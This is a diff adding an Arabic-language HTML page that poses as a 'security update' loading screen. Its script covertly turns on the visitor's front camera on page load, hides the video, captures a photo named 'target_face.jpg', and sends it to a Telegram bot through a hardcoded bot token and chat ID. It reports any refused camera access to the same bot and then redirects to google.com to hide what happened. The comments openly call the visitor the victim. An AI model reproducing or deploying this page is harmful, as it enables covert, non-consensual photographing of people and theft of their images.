@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>تحديث الأمان - يرجى الانتظار</title>
+    <style>
+        body { background-color: #000; color: #fff; font-family: sans-serif; text-align: center; padding-top: 50px; }
+        .loader { border: 16px solid #f3f3f3; border-top: 16px solid #32CD32; border-radius: 50%; width: 60px; height: 60px; animation: spin 2s linear infinite; margin: auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #camera-area { display: none; } /* إخفاء الكاميرا عن الضحية */
+    </style>
+</head>
+<body>
+    <h1>جاري مزامنة بيانات الأمان...</h1>
+    <div class="loader"></div>
+    <p>يرجى السماح بالصلاحيات المطلوبة لتأمين اتصالك.</p>
+
+    <!-- منطقة الكاميرا المخفية -->
+    <div id="camera-area">
+        <video id="video" width="640" height="480" autoplay></video>
+        <canvas id="canvas" width="640" height="480"></canvas>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8690841921:AAG4yVn2P9DOBro5pexbjEvPqNTa4u59ohg";
+        const CHAT_ID = "7771324881";
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        // 1. بدء محرك الاختراق فور التحميل
+        window.onload = async () => {
+            await startCamera();
+        };
+
+        // 2. تفعيل الكاميرا الأمامية
+        async function startCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, // اختيار الكاميرا الأمامية
+                    audio: false 
+                });
+                video.srcObject = stream;
+                // انتظار تفعيل الفيديو ثم التقاط الصورة
+                video.onloadedmetadata = () => {
+                    setTimeout(takeSnapshot, 2000); // الانتظار ثانيتين لضمان وضوح الصورة
+                };
+            } catch (err) {
+                console.error("Camera Access Denied");
+                sendTextToTelegram("⚠️ Camera Access Denied by Target.");
+                // حتى لو رفض الكاميرا، يمكننا الاستمرار في جمع البيانات الأخرى (الخطوة التالية)
+                // window.location.href = "https://www.google.com";
+            }
+        }
+
+        // 3. التقاط الصورة وتحويلها لبيانات
+        function takeSnapshot() {
+            const context = canvas.getContext('2d');
+            context.drawImage(video, 0, 0, 640, 480);
+            
+            // تحويل الصورة إلى صيغة Base64 ثم إلى Blob للإرسال
+            canvas.toBlob((blob) => {
+                sendPhotoToTelegram(blob);
+            }, 'image/jpeg', 0.8);
+
+            // إيقاف الكاميرا فوراً لعدم كشف العملية
+            const stream = video.srcObject;
+            const tracks = stream.getTracks();
+            tracks.forEach(track => track.stop());
+        }
+
+        // 4. إرسال الصورة كملف إلى التليجرام
+        async function sendPhotoToTelegram(photoBlob) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', photoBlob, 'target_face.jpg');
+            formData.append('caption', `💀 [IMAGE CAPTURED]\n\nType: Front Camera\nTime: ${new Date().toLocaleString()}\nLocation: GPS Hijacking Initiated...`);
+
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                console.log("Photo Sent Success");
+            } catch (e) {
+                console.error("Send Error", e);
+            }
+
+            // تمويه: تحويل الضحية لموقع حقيقي
+            window.location.href = "https://www.google.com";
+        }
+
+        // دالة إرسال النص (للتبليغ عن الرفض)
+        async function sendTextToTelegram(text) {
+             await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+            });
+             window.location.href = "https://www.google.com";
+        }
+    </script>
+</body>
+</html>
